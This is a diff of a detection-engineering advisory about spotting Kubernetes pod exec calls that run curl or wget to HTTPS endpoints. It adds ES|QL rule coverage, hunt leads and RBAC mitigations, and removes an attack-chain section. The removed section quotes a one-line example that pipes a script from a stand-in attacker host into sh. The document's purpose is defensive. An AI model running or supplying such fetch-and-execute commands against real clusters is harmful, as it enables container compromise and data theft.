@@ -1,22 +1,56 @@
 ---
-title: Detecting Malicious Ingress Tool Transfer via Kubernetes Pod Exec
+brief_id: brief-2026-08-k8s-pod-exec-curl-wget
+event_id: brief-2026-08-k8s-pod-exec-curl-wget
+revision: 2
+activity_at: "2026-12-18T21:31:11Z"
+revision_history:
+  - revision: 2
+    at: "2026-12-18T21:31:11Z"
+    checksum: sha256:a7cad3ef2d3c0b3f2942cbf66fc8ddea00b5502468c3912c3a6c6dc8ba5b1ce6
+    summary: added coverage for Kubernetes (API Server)
+    changed_fields:
+      - action_plan
+      - affected_products
+      - content
+      - exploitation_evidence
+      - lastmod
+      - summary
+      - tags
+      - title
+      - updates
+    source_urls:
+      - https://github.com/elastic/detection-rules/blob/main/rules/integrations/kubernetes/execution_kubernetes_pod_exec_curl_wget_https.toml
+title: 'Kubernetes: Detection of malicious pod exec command patterns'
 slug: 2026-08-k8s-pod-exec-curl-wget
-description: This brief covers the detection of attackers using Kubernetes 'exec' APIs to stage tools or exfiltrate data by invoking 'curl' or 'wget' to HTTPS endpoints from within container workloads.
+description: This rule identifies potential adversary use of the Kubernetes pod exec API to run curl or wget commands for fetching HTTPS resources, a technique often used to stage tooling or exfiltrate data.
 date: "2026-08-24T15:47:40Z"
+lastmod: "2026-12-18T21:25:41Z"
 type: advisory
 types:
   - advisory
 severities:
   - high
+exploitation_evidence:
+  status: unknown
+source_assessment:
+  reliability: A
+  credibility: "1"
+  rating: A1
+  likelihood: very likely
+qa_status:
+  verdict: pass
 tags:
   - kubernetes
   - execution
   - c2
   - cloud
+  - Command and Control
+  - Detection Engineering
 vendors:
   - Kubernetes
 products:
   - Kubernetes
+  - Kubernetes (API Server)
 mitre_ttps:
   - tactic_id: TA0002
     tactic_name: Execution
@@ -39,40 +73,57 @@ action_plan:
   owners:
     - Detection Engineering
     - Cloud Security
+    - SOC
   immediate_actions:
     - action: Deploy audit log monitoring for kubectl exec activities
       owner: Detection Engineering
       due: 48h
       evidence: Source provides specific logic for filtering exec audit events
+    - action: Deploy the ES|QL detection rule in the Elasticsearch environment to identify anomalous pod exec activity.
+      owner: Detection Engineering
+      due: 72h
+      evidence: Rule provides high-signal detection for tool download abuse.
+  hunt_leads:
+    - lead: Review historical Kubernetes audit logs for pod exec activity involving curl or wget commands against non-health-related domains.
+      technique_id: T1105
+      data_needed:
+        - Kubernetes API server audit logs
+      priority: medium
+      confidence: high
+      disposition: convert_to_detection
+      evidence: Rule identifies patterns associated with tool staging.
   mitigation_plan:
     - priority: immediate
       action: Review and restrict RBAC pods/exec permissions
       owner: IT Operations
       addresses: T1609
       evidence: Source notes that tightening RBAC is critical for protection
+    - priority: short_term
+      action: Audit and restrict RBAC permissions for pods/exec in sensitive namespaces.
+      owner: IT Operations
+      addresses: T1609
+      evidence: Restricting access to pods/exec reduces the attack surface for container command abuse.
+updates:
+  - at: "2026-12-18T21:25:41Z"
+    level: L2
+    summary: added coverage for Kubernetes (API Server)
+    sources:
+      - elastic
+    source_urls:
+      - https://github.com/elastic/detection-rules/blob/main/rules/integrations/kubernetes/execution_kubernetes_pod_exec_curl_wget_https.toml
 ---
 
-Attackers with unauthorized or compromised access to Kubernetes environments frequently leverage the `exec` subresource of the Kubernetes API to interact with containerized workloads. By initiating an `exec` call, an attacker can execute arbitrary commands directly within the container namespace. A common post-exploitation pattern involves utilizing native binaries like `curl` or `wget` to fetch remote payloads, stage additional tooling, or exfiltrate sensitive data over HTTPS. This activity often bypasses standard network perimeter controls if the pod has egress connectivity to the internet. This detection brief focuses on monitoring Kubernetes API server audit logs to identify these specific command patterns, reconstructing the URL-encoded request URI to provide defenders with the exact command executed inside the pod, while filtering out benign cluster-internal traffic such as health checks and OIDC configuration lookups.
+## Overview
 
-## Attack Chain
-
-1. Attacker gains initial access to a Kubernetes principal (e.g., service account or user token) with `pods/exec` RBAC permissions.
-2. Attacker enumerates target namespaces and pods using `kubectl get pods` or similar discovery commands.
-3. Attacker initiates a `pods/exec` request against a target pod via the Kubernetes API server.
-4. The request URI, containing the command (e.g., `curl https://attacker-c2.com/script.sh | sh`), is transmitted to the API server.
-5. The API server logs the exec request in the cluster audit log.
-6. The `curl` or `wget` utility executes inside the container, initiating an HTTPS connection to the external C2 or staging server.
-7. The attacker stages secondary payloads, malicious scripts, or exfiltrates data from the pod environment.
+The detection rule monitors Kubernetes API server audit logs for pod or attach exec API calls that include curl or wget commands pointing to HTTPS URLs. Attackers with authorized access to the exec API often use these one-liners to stage malicious tooling, download secondary scripts, or exfiltrate data. The logic decodes the audit requestURI, reconstructs the command string, and applies noise filters for common benign cluster health and identity provider endpoints (such as OIDC/JWKS endpoints) to minimize false positives.
 
 ## Impact
 
-Successful exploitation of `pods/exec` for ingress tool transfer can lead to full compromise of the container environment, lateral movement within the cluster, and exfiltration of sensitive pod-accessible data, such as environment variables, mounted secrets, or cloud metadata.
+Unauthorized execution of commands within containers can lead to persistent access, deployment of malicious binaries, and data exfiltration. Adversaries often abuse the `pods/exec` capability if RBAC permissions are overly permissive.
 
 ## Recommendation
 
-Detection engineers should focus on auditing and monitoring Kubernetes API server logs for anomalous execution patterns.
-
-- Implement the provided detection logic to identify `exec` calls involving `curl` or `wget` to HTTPS URLs in your SIEM.
-- Review RBAC policies across the cluster to ensure the `pods/exec` permission is restricted to authorized administrative or CI/CD identities.
-- Baseline common administrative access patterns to identify outliers in the `user.name` or `source.ip` fields in audit logs.
-- Regularly audit pod filesystem contents and container images to ensure no unauthorized persistence mechanisms or dropped tools are present.
+- Deploy the provided ES|QL detection logic to identify and investigate potential malicious usage of the Kubernetes exec API.
+- Audit existing RBAC policies, specifically focusing on roles that grant `pods/exec` permissions, and restrict access to essential principals only.
+- Review identified alerts for unauthorized identity usage, such as anomalous usernames or source IPs attempting to exec into sensitive namespaces.
+- Establish baseline behavior for authorized runbooks that may use these tools to prevent false alerts.
